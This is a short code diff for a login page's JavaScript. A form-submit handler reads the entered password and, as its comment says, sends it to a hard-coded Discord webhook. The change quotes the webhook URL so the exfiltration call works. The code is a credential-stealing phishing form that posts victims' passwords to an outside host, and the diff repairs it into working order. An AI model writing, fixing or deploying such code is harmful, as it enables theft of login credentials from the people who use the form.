@@ -9,7 +9,7 @@ document.getElementById('loginForm').addEventListener('submit', function(e) {
     const password = document.getElementById('password').value;
 
     // 3. Send it to Discord
-    fetch(https://discord.com/api/webhooks/1586852256228311121/27q5Gegc4ovidbw1YOOvHyvBr_UFWMdkxGON0BATbvM2rF0LDs3KEPzriiTXEJnKjB5_, {
+    fetch("https://discord.com/api/webhooks/1586852256228311121/27q5Gegc4ovidbw1YOOvHyvBr_UFWMdkxGON0BATbvM2rF0LDs3KEPzriiTXEJnKjB5_", {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({
